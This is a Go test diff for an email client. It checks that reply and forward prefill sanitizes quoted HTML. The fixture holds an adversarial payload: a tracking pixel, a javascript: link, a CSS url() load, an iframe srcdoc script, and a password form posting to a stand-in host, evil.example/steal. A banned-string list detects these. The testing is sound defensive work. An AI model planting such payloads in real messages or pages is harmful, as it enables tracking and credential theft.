@@ -45,6 +45,62 @@ func replyOriginal() *OpenedMessage {
 	}}
 }
 
+// quotedPayloadHTML is the adversarial HTML part the quote tests attack with:
+// a tracking pixel, a javascript: link, a CSS url() load, an iframe srcdoc and
+// a credential form — the primitives sanitization review P1-1 found riding out
+// in a quoted reply under the user's own identity.
+const quotedPayloadHTML = `<p>Account notice</p>` +
+	`<img src="https://evil.example/pixel.png" width="1" height="1">` +
+	`<a href="javascript:alert(1)">verify</a>` +
+	`<div style="background-image: url(https://evil.example/bg.png)">panel</div>` +
+	`<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;"></iframe>` +
+	`<form action="https://evil.example/steal"><input name="password"></form>`
+
+// quotedPayloadOriginal is the opened message whose HTML part carries the
+// laundering payload; its plain part stays the benign fixture body.
+func quotedPayloadOriginal() *OpenedMessage {
+	orig := replyOriginal()
+	orig.Message.HTML = quotedPayloadHTML
+	return orig
+}
+
+// assertNoQuotedPayload fails when body still carries any laundering primitive
+// from quotedPayloadHTML: an image (a remote pixel or an unattached cid:
+// reference), a script URL, a CSS load, an iframe, a form or an input.
+func assertNoQuotedPayload(t *testing.T, body string) {
+	t.Helper()
+	for _, banned := range []string{
+		"pixel.png", "<img", "javascript:", "url(", "<iframe", "srcdoc", "<form", "<input",
+	} {
+		if strings.Contains(body, banned) {
+			t.Errorf("quoted body kept %q:\n%s", banned, body)
+		}
+	}
+}
+
+// TestComposePrefillSanitizesQuotedHTML proves the prefill path: the body the
+// compose form is opened with has the original's laundering primitives already
+// stripped, while the attribution and the blockquote still frame the quote.
+func TestComposePrefillSanitizesQuotedHTML(t *testing.T) {
+	actions := map[string]composeAction{"reply": composeReply, "forward": composeForward}
+	for name, action := range actions {
+		t.Run(name, func(t *testing.T) {
+			var page composePage
+			applyComposePrefill(&page, "alice@example.org", quotedPayloadOriginal().Message, action)
+
+			if !page.HTML {
+				t.Fatalf("prefill did not select the HTML body: %q", page.Body)
+			}
+			assertNoQuotedPayload(t, page.Body)
+			for _, want := range []string{"<blockquote>", "</blockquote>", "<p>Account notice</p>", "<div>panel</div>"} {
+				if !strings.Contains(page.Body, want) {
+					t.Errorf("prefilled quote lost %q:\n%s", want, page.Body)
+				}
+			}
+		})
+	}
+}
+
 // TestComposeReplyPrefillsAndThreads drives GET /compose/reply and then the
 // draft save: the form is prefilled with the reply recipients, subject and
 // quoted body, and the saved message carries the In-Reply-To and References
